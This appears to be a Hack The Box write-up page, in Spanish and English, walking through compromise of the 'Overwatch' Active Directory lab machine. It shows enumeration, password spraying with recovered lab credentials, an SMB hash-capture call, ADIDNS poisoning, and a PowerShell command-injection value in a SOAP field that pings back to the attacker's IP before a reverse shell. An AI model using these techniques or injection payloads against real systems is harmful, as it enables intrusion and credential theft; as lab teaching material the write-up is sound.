@@ -1,0 +1,248 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Overwatch - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Overwatch, una máquina medium de Hack The Box con Active Directory, WinRM, SQL.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Overwatch</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-05-06">6 de mayo de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>24 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">WinRM</span>
+                <span class="writeup-tag">SQL</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Pivoting</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/overwatch/overwatch.png"
+              alt="Overwatch"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/01.png" alt="SMB 10.129.244.81 445 5200401 *1 Windows Server 2022 Build 20348 x64 (name:5200401) (dom" width="1660" height="149" loading="lazy" decoding="async"></figure>
+          <p>We are facing a DC Machine</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/02.png" alt="» nmap -p53,88,135,139,389,445,464,593,636,3268,3269, 3389, 5985, 6520, 9389, 49664 , 4966" width="1637" height="957" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/03.png" alt=") smbmap -H 10.129.244.81 -u 'null" width="1144" height="350" loading="lazy" decoding="async"></figure>
+          <p>We have access to a shared folder named "software$"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/04.png" alt="Try help to get a list of possible commands." width="925" height="251" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/05.png" alt="EntityFramework.SqlServer.dll AH 591752" width="1006" height="563" loading="lazy" decoding="async"></figure>
+          <p>;/</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/06.png" alt="SQLite.Interop.dll AH 2005688 Sat Sep 28 15:18:20 2024" width="978" height="247" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/07.png" alt="remove invariant=System.Data.SQLite /add name=SQLite Data Provider invariant=Syste" width="1840" height="105" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/08.png" alt="add baseAddress=http://overwatch.htb:8000/MonitorService /" width="875" height="108" loading="lazy" decoding="async"></figure>
+          <p>El servicio corre en el puerto 8000</p>
+          <p>Debe ser un puerto interno</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/09.png" alt=" rpcclient 10.129.244.81 -U '" width="441" height="85" loading="lazy" decoding="async"></figure>
+          <p>Dado a que podemos usar rpcclient como usuarios anónimos, vamos a enumerar usuarios en el sistema</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/10.png" alt=" nxc smb 10.129.244.81 -u '.' -p '' --rid-brute 10000" width="603" height="50" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/11.png" alt=") nxc smb 10.129.244.81 -u '." width="1675" height="901" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/12.png" alt="@ =/home/lordvortex/Academy/HTB/maquina/content » &amp; » v  cat users  awk -F ' ' '{print $6" width="1836" height="125" loading="lazy" decoding="async"></figure>
+          <p>Vamos a enumerar usuario válidos en el dominio con kerbrute</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/13.png" alt=") kerbrute userenum --dc 10.129.244.81 -d overwatch.htb users" width="969" height="859" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/14.png" alt="2026/05/06 14:23:31  Done! Tested 128 usernames (109 valid) in 1.618 seconds" width="1059" height="120" loading="lazy" decoding="async"></figure>
+          <p>Tenemos una lista nueva de usuarios válidos</p>
+          <p>Ya que el puerto 88 está expuesto, podemos intentar un ASrep roasting attack</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/15.png" alt=" impacket-GetNPUsers overwatch.htb/ -no-pass -usersfile users" width="916" height="500" loading="lazy" decoding="async"></figure>
+          <p>Ni uno ;(</p>
+          <p>Debemos volver a enumerar los compartidos</p>
+          <p>Al examoinar el overwatch.exe con ILSpy nos encontramos con las siguientes credenciales</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/16.png" alt="for ex. property getter/setter access. To get optimal decompilation results, please manual" width="1179" height="405" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/17.png" alt="SMB 10.129.56.73 445 5200401 *1 Windows Server 2022 Build 20348 x64 (name:5200401) (doma" width="1692" height="225" loading="lazy" decoding="async"></figure>
+          <p>Veamos si nos sirven para MSSQL</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/18.png" alt="MssQL 10.129.56.73 6520 5200401 * Windows Server 2022 Build 20348 (name:5200401) (domain" width="1398" height="144" loading="lazy" decoding="async"></figure>
+          <p>Vamos a realizar un password spraying</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/19.png" alt=" kerbrute passwordspray -d overwatch.htb --dc 10.129.56.73 users TIOLKcfHzZwiVv --downgra" width="1919" height="468" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/20.png" alt=" smbmap -H 10.129.56.73 -u sqlsvc -p TIOLKcfHzZwiVv" width="1159" height="396" loading="lazy" decoding="async"></figure>
+          <p>Sí son credenciales válidas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/21.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1171" height="316" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/22.png" alt="SQL (OVERWATCH\sqlsvc guest@master) SELECT name FROM master.dbo.sysdatabases" width="846" height="219" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/23.png" alt="INFO(S200401\SQLEXPRESS): Line 1: Changed database context to 'overwatch'." width="876" height="113" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/24.png" alt="SQL (OVERWATCH\sqlsvc dbo@overwatch) SELECT table_name FROM overwatch.INFORMATION_SCHEMA." width="1125" height="154" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/25.png" alt="SQL (OVERWATCH\sqlsvc dbo@overwatch) SELECT * FROM Eventlog;" width="808" height="166" loading="lazy" decoding="async"></figure>
+          <p>Nada</p>
+          <p>Veamos si podemos ejecutar comando con xp_cmdshell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/26.png" alt="ERROR(S200401\SQLEXPRESS): Line 1: The EXECUTE permission was denied on the object 'xp_cmd" width="1554" height="185" loading="lazy" decoding="async"></figure>
+          <p>No tenemos permisos</p>
+          <p>Veamos si podemos impersonar a un usuario</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/27.png" alt="SQL (OVERWATCH\sqlsvc dbo@overwatch) SELECT distinct b.name FROM sys.server_permissions a" width="1919" height="211" loading="lazy" decoding="async"></figure>
+          <p>Veamos si tenemos servidores enlazados</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/28.png" alt="SQL (OVERWATCH\sqlsvc dbo@overwatch) SELECT srvname, isremote FROM sysservers" width="994" height="217" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un servidor enlazado</p>
+          <p>No lo podemos alcanzar por el momento</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/29.png" alt="SQL (-@overwatch) EXEC xp_dirtree '\\10.10.15.236\share\hey" width="1919" height="887" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el hash NTLMv2 de la máquina</p>
+          <p>Veamos si podemos crackearlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/30.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, None+Asserts, RELOC, SPIR, LLVM 15.0.6, SLEE" width="1572" height="413" loading="lazy" decoding="async"></figure>
+          <p>No posible</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/31.png" alt=" ldapdomaindump -u ‘'overwatch.htb\sqlsvc' -p TIOLKcfHzZwiVv 10.129.56.73" width="1025" height="276" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/32.png" alt="Remote Management Users" width="1824" height="73" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/33.png" alt="Adam Russell  Adam Russell" width="1828" height="105" loading="lazy" decoding="async"></figure>
+          <p>Corremos el bloodhound-python</p>
+          <p>Ahora, hay algo curioso que pasamos por alto cuando lo vimos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/34.png" alt="SQL (OVERWATCH\sqlsvc dbo@overwatch) SELECT srvname, isremote FROM sysservers" width="994" height="217" loading="lazy" decoding="async"></figure>
+          <p>Hay un servidor enlazado pero no apunta a ninguna máquina</p>
+          <p>Entonces, hay un vulnerabilidad en AD de este año que nos permite agregar un DNS Record</p>
+          <p>Qué tal si tratamos de poner nuestra dirección?</p>
+          <p>La vulnerabilidad se llama ADIDNS Poisoning</p>
+          <h2>Theory</h2>
+          <p>In order to function properly, Active Directory services need DNS. In that matter, Active Directory Domain Services (AD-DS) offer an integrated storage and replication service for DNS records. This is called Active Directory Integrated DNS (ADIDNS).</p>
+          <p>Just like any other domain name resolution spoofing attack, if an attacker is able to resolve requests with an arbitrary IP address, traffic gets hijacked, the attacker becomes a Man-in-the-Middle and further attacks can be operated.</p>
+          <p>Since ADIDNS zone DACL (Discretionary Access Control List) enables regular users to create child objects by default, attackers can leverage that and hijack traffic.</p>
+          <p>ADIDNS zones can be remotely edited</p>
+          <ul><li>with dynamic updates (a DNS specific protocol used by machine accounts to add and update their own DNS records). Users can create records if they don't exist, and they will have full control over it. By default, users that don't own a record will not be able to edit it, or to add another one with the same name, even if the type is different (A, AAAA, CNAME, MX, and so on).</li><li>by using LDAP to create dnsNode objects. While dynamic updates can't be used to inject a wildcard DNS record, LDAP can be (only if the record doesn't already exist, which is the case by default).</li></ul>
+          <h3>Wildcard records &amp; WINS</h3>
+          <blockquote><p>Wildcard records allow DNS to function in a very similar fashion to LLMNR/NBNS spoofing. Once you create a wildcard record, the DNS server will use the record to answer name requests that do not explicitly match records contained in the zone. (&lt;a href="https://blog.netspi.com/exploiting-adidns/#wildcard"&gt;source&lt;/a&gt;)</p></blockquote>
+          <p>💡 In some scenarios, adding a wildcard record to the proper ADIDNS zone won't work. This is usually due to the WINS forward lookup being enabled on that zone. WINS forward lookup makes the DNS server send a NBT-NS Query Request to a predefined WINS server when it receives an address record query for which it doesn't know the answer. In short, it serves the same purpose as the wildcard record. This feature needs to be disabled for the wildcard record to be used.</p>
+          <p>Podemos enumerar si el Wins está activo usando dnstool.py</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/35.png" alt="The state of WINS forward lookup can be enumerated with dnstool.py (Python). The" width="932" height="411" loading="lazy" decoding="async"></figure>
+          <p>Básicamente debemos enumerar los DNS Records y ver si uno que tenga 65281 como entry</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/36.png" alt=" dnstool.py -u 'overwatch.htb\sqlsvc' -p TIOLKcfHzZwiVv --record '@ --action 'query' 10.1" width="1366" height="723" loading="lazy" decoding="async"></figure>
+          <p>No hay</p>
+          <p>Y vemos que no hay uno SQL07</p>
+          <p>Por lo que nosotros podemos tratar de agregar ese DNS Record pero apuntando a nuestra máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/37.png" alt=" dnstool.py -u 'overwatch.htb\sqlsvc' -p TIOLKcfHzZwiVv --record '@' --action 'add' 10.12" width="1591" height="142" loading="lazy" decoding="async"></figure>
+          <p>Y si corremos el responder para ver si por si acaso alguien se está tratando de conectar a ese host</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/38.png" alt="NBT-NS, LLMNR &amp; MDNS Responder 3.1.3.0" width="651" height="193" loading="lazy" decoding="async"></figure>
+          <p>Y ahora tratamos de conectarnos desde MSSQL</p>
+          <p>When I checked the login mappings using EXEC sp_helplinkedsrvlogin;, it returned no rows. This meant there were <strong>no explicit mappings</strong> configured.</p>
+          <p>In SQL Server, linked server <strong>mapping</strong> defines how authentication is handled when connecting to the remote server. There are two main types:</p>
+          <ul><li><strong>Explicit Mapping</strong>: You manually map a local login to a specific remote username and password.</li><li><strong>Self Mapping</strong> (also called “be made using the login’s current security context”): No specific remote credentials are defined. Instead, SQL Server attempts to use the <strong>current security context</strong> of the connection.</li></ul>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/39.png" alt="INFO(S200401\SQLEXPRESS): Line 1: OLE DB provider MSOLEDBSQL for linked server SQLO7 r" width="1573" height="942" loading="lazy" decoding="async"></figure>
+          <p>We have some clear text credentials</p>
+          <p>Vamos a validar las credenciales</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/40.png" alt="SMB 10.129.59.8 445 5200401 * Windows Server 2022 Build 20348 x64 (name:5200401) (domain" width="1771" height="162" loading="lazy" decoding="async"></figure>
+          <p>Como vimos, este usuario puede conectarse con winRM</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/41.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_dete" width="848" height="312" loading="lazy" decoding="async"></figure>
+          <p>Vamos a subir el Sharphound para ver si podemos recolectar más cosas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/42.png" alt="2026-05-10T14:20:55.4768085-07 : 00 INFORMATION  CommonLib LDAPUtilsFound usable Domai" width="1355" height="245" loading="lazy" decoding="async"></figure>
+          <p>Nada bueno realmente</p>
+          <p>Vamos a enumerar procesos corriendo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/43.png" alt="Handles NPM(K) PM(K) Ws(K) CPU(s) Id SI ProcessName" width="1051" height="640" loading="lazy" decoding="async"></figure>
+          <p>Vemos el Overwatch process, que si nos acordamos, este corría por el puerto 8000 localmente</p>
+          <p>Veamos si sí es así</p>
+          <p>Vamos a enumerar puertos abiertos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/44.png" alt="*EVil-WinRMx PS C:\Users\sqlmgmt\Documents netstat -ano -p tcp  findstr LISTENING" width="1108" height="362" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/45.png" alt="*Evil-WinRM* PS C: \Users\sqlmgmt\Documents Get-Process -Id 4" width="744" height="149" loading="lazy" decoding="async"></figure>
+          <p>Curioso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/46.png" alt="*Evil-WinRM* PS C:\Users\sqlmgmt\Documents netsh http show servicestate  findstr :8000" width="979" height="131" loading="lazy" decoding="async"></figure>
+          <p>Vamos a traernos ese puerto con chisel</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/47.png" alt="+ CategoryInfo : NotSpecified: (2026/05/10 15:0....10.15.236:1234:String) , RemoteExcept" width="1275" height="733" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/48.png" alt="HTTP Error 404. The requested resource is not found." width="728" height="288" loading="lazy" decoding="async"></figure>
+          <p>Es curioso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/49.png" alt="http://127.0.0.1:8000 404 Not Found CountryRESERVEDZZ, HTTPServerMicrosoft-HTTPAPI/" width="1614" height="165" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/50.png" alt="add baseAddress=http://overwatch.htb:8000/MonitorService /" width="1033" height="174" loading="lazy" decoding="async"></figure>
+          <p>Si recordamos</p>
+          <p>Visitemos esa Url</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/51.png" alt="To test this service, you will need to create a client and use it to call the service. You" width="1230" height="927" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/52.png" alt="To test this service, you will need to create a client and use it to call the service. You" width="610" height="74" loading="lazy" decoding="async"></figure>
+          <p>Si accedemos a esta url con curl</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/53.png" alt="2004/08/addressing” xmlns :wsam=http: //www.w3.0rg/2007/05/addressing/metadata” xmlns:xsd" width="1899" height="813" loading="lazy" decoding="async"></figure>
+          <p>Es un SOAP</p>
+          <p>Vamos a guardarlo para analizarlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/54.png" alt="utput wsaw:Action=http://tempuri.org/IMonitoringService/KillProcessResponse message=tns" width="1569" height="945" loading="lazy" decoding="async"></figure>
+          <p>Nos dan las funciones y parámetros</p>
+          <p>Entonces, si nosotros nos acordamos</p>
+          <p>Todo esto se relaciona al ejecutable overwatch.exe</p>
+          <p>So, if we analize it</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/55.png" alt="string psCommand = Stop-Process -Name * + processName + * -Force';" width="585" height="792" loading="lazy" decoding="async"></figure>
+          <p>Tiene esta función, que parece ser la de acá</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/56.png" alt="wsdl:output wsaw:Action=http://tempuri.org/IMonitoringService/KillProcessResponse” messa" width="1419" height="188" loading="lazy" decoding="async"></figure>
+          <p>Y qué es lo curioso con esta función?</p>
+          <p>Bueno, vamos a analizarla</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/57.png" alt="Stop-Process -Name  + processName + * -Force;" width="565" height="58" loading="lazy" decoding="async"></figure>
+          <p>Parece que está formando un comando de powershell con lo que se le pasa como el parámetro "processName"</p>
+          <p>Entonces, vamos revisándolo paso a paso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/58.png" alt="Runspace runspace = RunspaceFactory.CreateRunspace();" width="501" height="92" loading="lazy" decoding="async"></figure>
+          <p>Esto crea un entorno en powershell embebido</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/59.png" alt="Pipeline pipeline = runspace.Createl" width="387" height="32" loading="lazy" decoding="async"></figure>
+          <p>Esto crea un pipeline de ejecución. Un pipeline es donde se agregan comandos de powershell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/60.png" alt="pipeline.get Commands().AddScript(psCommand);" width="391" height="25" loading="lazy" decoding="async"></figure>
+          <p>Agrega el comando que formó</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/61.png" alt="pipeline.get_Commands().Add(Out-String);" width="369" height="24" loading="lazy" decoding="async"></figure>
+          <p>Esto solo es para que el output se convierta a string</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/62.png" alt="CollectionPSObject collection = pipeline.Invoke();" width="464" height="27" loading="lazy" decoding="async"></figure>
+          <p>Aquí se ejecuta el script</p>
+          <p>Entonces, parece que en toda esta función no hay nada de sanitización sobre lo que se une al comando a ejecutar, por lo que podríamos tener un arbitrary command execution</p>
+          <p>Vamos a intentarlo</p>
+          <p>Entonces, si revisamos el XML de nuevo para ver cómo poder ejecutar la función con el SOAP</p>
+          <p>El XML que descargamos nos muestra esa información, pero este de acá</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/63.png" alt="You can also access the service description as a single file:" width="522" height="62" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/64.png" alt="xs:element name=KillProcess" width="1089" height="164" loading="lazy" decoding="async"></figure>
+          <p>Nos dice que recibe un parámetro llamado processName</p>
+          <p>Entonces, dado que es powershell, nosotros podríamos tratar de inyectar algo como lo siguiente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/65.png" alt="Respuesta desde 8.8.8.8: bytes=32 tiempo=575ms TTL=113" width="802" height="289" loading="lazy" decoding="async"></figure>
+          <p>Pero poniendo nuestra IP y viendo si nos llega la traza</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/66.png" alt="soap:Envelope xmlns:soap=http://schemas.xmlsoap.org/soap/envelope/ xmlns:xsi=http://ww" width="1880" height="224" loading="lazy" decoding="async"></figure>
+          <p>Algo así queda la estructura que debemos mandar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/67.png" alt="s:Envelope xmlns:s=http://schemas.xmlsoap.org/soap/envelope/s:BodyKil1ProcessRespon" width="1919" height="709" loading="lazy" decoding="async"></figure>
+          <p>Ok, pero si vemos la respuesta nos dice</p>
+          <p>Ping request could not find host 10.10.15.236#. Please check the name and try again.&amp;#xD; &amp;#xD;</p>
+          <p>el ping sí se está ejecutando</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/68.png" alt="processNamejeje; ping -n 1 10.10.15.236 #/processName" width="644" height="75" loading="lazy" decoding="async"></figure>
+          <p>Ahí sí debe funcionar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/69.png" alt="19:49:22.156386 IP 10.129.59.8  10.10.15.236: ICMP echo request, id 1, seq 1, length 40" width="1861" height="806" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un RCE</p>
+          <p>Vamos a entablarnos una reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/70.png" alt="soap:Envelope xmlns:soap=http://schemas.xmlsoap.org/soap/envelope/ xmlns:xsi=http://ww" width="1875" height="249" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/overwatch/71.png" alt="Copyright (C) 2015 Microsoft Corporation. All rights reserved." width="1919" height="790" loading="lazy" decoding="async"></figure>
+          <p>Tuvimos que usar el obfuscado porque no nos dejaba entablar la conexión</p>
+        </div>
+  </article>
+</body>
+</html>
